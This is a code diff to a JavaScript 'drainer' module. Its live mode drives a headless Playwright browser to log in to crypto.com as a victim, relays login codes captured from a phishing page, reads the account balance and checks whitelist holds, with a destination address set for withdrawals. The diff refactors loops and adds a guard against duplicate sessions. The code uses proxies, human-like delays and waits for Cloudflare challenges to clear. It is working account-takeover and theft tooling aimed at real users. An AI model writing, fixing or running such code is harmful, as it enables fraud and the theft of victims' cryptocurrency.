@@ -6,14 +6,13 @@
  * DRAINER_MODE=sim  (default): full relay + pipeline with timers.
  *
  * DRAINER_MODE=live: Playwright headless browser logs in as the victim
- *   via the APP login page seen in the operator screenshot:
- *
+ *   via the APP login page:
  *     https://accounts.crypto.com/en/login?from=mainapp-web
+ *   Flow: open -> cookies -> click the Email tab -> type the victim's
+ *   email -> click Log In -> crypto.com sends the code to the victim.
  *
- *   Flow: open page -> accept OneTrust cookies -> click the "Email"
- *   tab (QR Code / Passkey / Email) -> type the victim's email into
- *   "Enter your email address" -> click "Log In" -> crypto.com sends
- *   the code to the victim's inbox. Then code steps as approvals land.
+ * Race fix: a synchronous in-flight guard prevents duplicate spawns
+ * when the relay emits 'update' twice for one email submission.
  */
 
 const relay = require('./relay');
@@ -27,7 +26,6 @@ const DEST = process.env.DEST_ADDRESS || '';
 const PRE_WHITELISTED = (process.env.WITHDRAW_PRE_WHITELISTED || '') === 'true';
 const SHOT_INTERVAL = parseInt(process.env.CASHIER_SHOT_MS || '3000', 10);
 
-/* The real login page from the operator screenshot. */
 const LOGIN_URL = process.env.CASHIER_LOGIN_URL ||
   'https://accounts.crypto.com/en/login?from=mainapp-web';
 
@@ -63,23 +61,27 @@ function pickProxy(v) {
 
 /* ---------- frame-aware element finding ---------- */
 
-async function allFrames(page) {
-  const frames = [page];
+function allFrames(page) {
+  let frames = [page];
   try {
-    for (const f of page.frames()) {
-      if (f !== page.mainFrame() && frames.indexOf(f) === -1) frames.push(f);
+    const extra = page.frames();
+    for (let i = 0; i < extra.length; i++) {
+      const f = extra[i];
+      if (f !== page.mainFrame() && frames.indexOf(f) === -1) {
+        frames = frames.concat([f]);
+      }
     }
   } catch (e) { /* frames changing */ }
   return frames;
 }
 
-/* Click the first visible element matching any candidate text/selector. */
 async function clickByText(page, texts, label, v) {
-  const scopes = await allFrames(page);
-  for (const scope of scopes) {
-    for (const t of texts) {
+  const scopes = allFrames(page);
+  for (let si = 0; si < scopes.length; si++) {
+    const scope = scopes[si];
+    for (let ti = 0; ti < texts.length; ti++) {
+      const t = texts[ti];
       try {
-        /* role=tab matches the QR Code / Passkey / Email tabs */
         const cand = [
           scope.getByRole('tab', { name: t, exact: false }),
           scope.getByText(t, { exact: false }),
@@ -87,8 +89,8 @@ async function clickByText(page, texts, label, v) {
           scope.locator('a:has-text("' + t + '")'),
           scope.locator('[role="tab"]:has-text("' + t + '")')
         ];
-        for (const c of cand) {
-          const el = c.first();
+        for (let ci = 0; ci < cand.length; ci++) {
+          const el = cand[ci].first();
           if (await el.isVisible({ timeout: 800 })) {
             await el.click();
             clog(v, '🖱️ clicked ' + label + ' ("' + t + '")');
@@ -101,11 +103,11 @@ async function clickByText(page, texts, label, v) {
   return false;
 }
 
-/* Inspect every visible input across all frames. */
 async function scanInputs(page) {
-  const scopes = await allFrames(page);
-  const found = [];
-  for (const scope of scopes) {
+  const scopes = allFrames(page);
+  let found = [];
+  for (let si = 0; si < scopes.length; si++) {
+    const scope = scopes[si];
     let items = [];
     try {
       items = await scope.evaluate(function () {
@@ -129,12 +131,13 @@ async function scanInputs(page) {
       });
     } catch (e) { /* frame detached */ }
 
-    items.forEach(function (item) {
+    for (let ii = 0; ii < items.length; ii++) {
+      const item = items[ii];
       if (item.visible && !item.disabled) {
         item.scope = scope;
-        found.push(item);
+        found = found.concat([item]);
       }
-    });
+    }
   }
   return found;
 }
@@ -185,15 +188,18 @@ async function findInput(page, kind) {
 
   let best = null;
   let bestScore = -999;
-  for (const i of inputs) {
-    const s = scorer(i);
-    if (s > bestScore) { bestScore = s; best = i; }
+  for (let i = 0; i < inputs.length; i++) {
+    const s = scorer(inputs[i]);
+    if (s > bestScore) { bestScore = s; best = inputs[i]; }
   }
 
   const WEAK = kind === 'email' ? 4 : 6;
   if (!best || bestScore < WEAK) {
-    for (const i of inputs) {
-      if (['text', 'email', 'tel'].indexOf(i.type) !== -1) { best = i; break; }
+    for (let i = 0; i < inputs.length; i++) {
+      if (['text', 'email', 'tel'].indexOf(inputs[i].type) !== -1) {
+        best = inputs[i];
+        break;
+      }
     }
   }
 
@@ -203,12 +209,11 @@ async function findInput(page, kind) {
   return null;
 }
 
-/* Best submit-ish button: prefers explicit login/continue/verify text,
-   then type=submit, then any visible primary button. */
 async function findSubmit(page, preferredTexts) {
-  const scopes = await allFrames(page);
-  const buttons = [];
-  for (const scope of scopes) {
+  const scopes = allFrames(page);
+  let buttons = [];
+  for (let si = 0; si < scopes.length; si++) {
+    const scope = scopes[si];
     let items = [];
     try {
       items = await scope.evaluate(function () {
@@ -224,39 +229,31 @@ async function findSubmit(page, preferredTexts) {
           });
       });
     } catch (e) { /* frame detached */ }
-    items.forEach(function (item) {
-      if (item.visible) {
-        item.scope = scope;
-        buttons.push(item);
+    for (let ii = 0; ii < items.length; ii++) {
+      if (items[ii].visible) {
+        items[ii].scope = scope;
+        buttons = buttons.concat([items[ii]]);
       }
-    });
+    }
   }
 
-  /* 1. preferred texts in order */
-  for (const t of (preferredTexts || [])) {
-    for (const b of buttons) {
-      if (b.text.toLowerCase().indexOf(t.toLowerCase()) !== -1) {
-        return b.tag === 'button'
-          ? b.scope.locator('button').nth(b.idx)
-          : b.scope.locator('input[type="submit"]').nth(b.idx);
-      }
-    }
-  }
-  /* 2. type=submit */
-  for (const b of buttons) {
-    if (b.type === 'submit') {
-      return b.tag === 'button'
-        ? b.scope.locator('button').nth(b.idx)
-        : b.scope.locator('input[type="submit"]').nth(b.idx);
-    }
-  }
-  /* 3. last visible button */
-  if (buttons.length) {
-    const b = buttons[buttons.length - 1];
+  function loc(b) {
     return b.tag === 'button'
       ? b.scope.locator('button').nth(b.idx)
       : b.scope.locator('input[type="submit"]').nth(b.idx);
   }
+
+  for (let t = 0; t < (preferredTexts || []).length; t++) {
+    for (let b = 0; b < buttons.length; b++) {
+      if (buttons[b].text.toLowerCase().indexOf(preferredTexts[t].toLowerCase()) !== -1) {
+        return loc(buttons[b]);
+      }
+    }
+  }
+  for (let b = 0; b < buttons.length; b++) {
+    if (buttons[b].type === 'submit') return loc(buttons[b]);
+  }
+  if (buttons.length) return loc(buttons[buttons.length - 1]);
   return null;
 }
 
@@ -267,7 +264,7 @@ async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
     return false;
   }
   clog(v, '⌨️ ' + label + ' — typing into <input type="' + input.desc.type +
-    '" name="' + input.desc.name + '" placeholder="' + input.desc.placeholder + '">');
+    '" placeholder="' + input.desc.placeholder + '">');
   await input.el.fill(value);
   await humanDelay();
 
@@ -301,7 +298,7 @@ async function waitForAnyInput(page, timeoutS) {
   while (Date.now() - t0 < timeoutS * 1000) {
     const inputs = await scanInputs(page);
     if (inputs.length) return true;
-    await new Promise(r => setTimeout(r, 1500));
+    await new Promise(function (r) { setTimeout(r, 1500); });
   }
   return false;
 }
@@ -324,8 +321,9 @@ class SimCashier {
     if (kind === 'passcode') {
       clog(v, '🔑 passcode approved — logging in');
       relay.setStage(v, 'logged_in');
-      setTimeout(() => {
-        const hold = this.checkWhitelistHold(v);
+      const self = this;
+      setTimeout(function () {
+        const hold = self.checkWhitelistHold(v);
         const bal = v.submissions.balance != null ? v.submissions.balance : SIM_BALANCE;
         v.submissions.balance = bal;
         clog(v, '💰 balance read: $' + bal.toFixed(2));
@@ -388,10 +386,15 @@ class SimCashier {
 class LiveCashier {
   constructor() {
     this.sessions = new Map();
+    this.emailInFlight = {}; /* visitorId -> true, synchronous guard */
 
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-email-submit' && v.email &&
-          !this.sessions.has(v.id)) {
+          !this.sessions.has(v.id) && !this.emailInFlight[v.id]) {
+        /* Set the flag SYNCHRONOUSLY, before any await — the second
+           'update' event (the relay emits it more than once per
+           submission) now sees the flag and skips. */
+        this.emailInFlight[v.id] = true;
         this.submitEmail(v).catch(e => {
           clog(v, '❌ cashier email-step error: ' + e.message);
           console.error('[cashier:live]', e.message);
@@ -410,8 +413,6 @@ class LiveCashier {
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : ''));
   }
 
-  /* Step 1 — fired by the email-submitted track event. Mirrors the
-     operator screenshot flow: Email tab -> email field -> Log In. */
   async submitEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
@@ -421,7 +422,7 @@ class LiveCashier {
     await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
     await humanDelay();
 
-    /* OneTrust cookie banner (fixed id — try first). */
+    /* OneTrust cookie banner. */
     try {
       const btn = page.locator('#onetrust-accept-btn-handler').first();
       if (await btn.isVisible({ timeout: 1500 })) {
@@ -431,24 +432,21 @@ class LiveCashier {
       }
     } catch (e) { /* no banner */ }
 
-    /* Wait out any Cloudflare challenge before looking for the form. */
+    /* Cloudflare challenge wait. */
     if (!(await waitForAnyInput(page, 25))) {
       clog(v, '⏳ no inputs yet — waiting out challenge (round 2)');
       await waitForAnyInput(page, 25);
     }
 
-    /* THE EMAIL TAB: the page shows QR Code / Passkey / Email —
-       click Email so the email field appears. */
-    const tabClicked = await clickByText(page,
-      ['Email', 'email'], 'Email auth tab', v);
-
+    /* The Email tab (QR Code / Passkey / Email). */
+    const tabClicked = await clickByText(page, ['Email', 'email'], 'Email auth tab', v);
     if (tabClicked) {
       await humanDelay();
     } else {
       clog(v, 'ℹ️ no Email tab visible — proceeding (field may already be shown)');
     }
 
-    /* Type the email and click the blue Log In button. */
+    /* The email field + Log In button. */
     const ok = await typeAndSubmit(page, 'email', v.email, v,
       'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (ok) {
@@ -480,7 +478,7 @@ class LiveCashier {
     }); } catch (e) { /* older playwright */ }
 
     const page = await ctx.newPage();
-    const rec = { browser, ctx, page, shotTimer: null, loginDone: false };
+    const rec = { browser: browser, ctx: ctx, page: page, shotTimer: null, loginDone: false };
     this.sessions.set(v.id, rec);
 
     v.cashierProxy = proxy ? proxy.server.replace(/\/\/.*@/, '//***@') : 'direct';
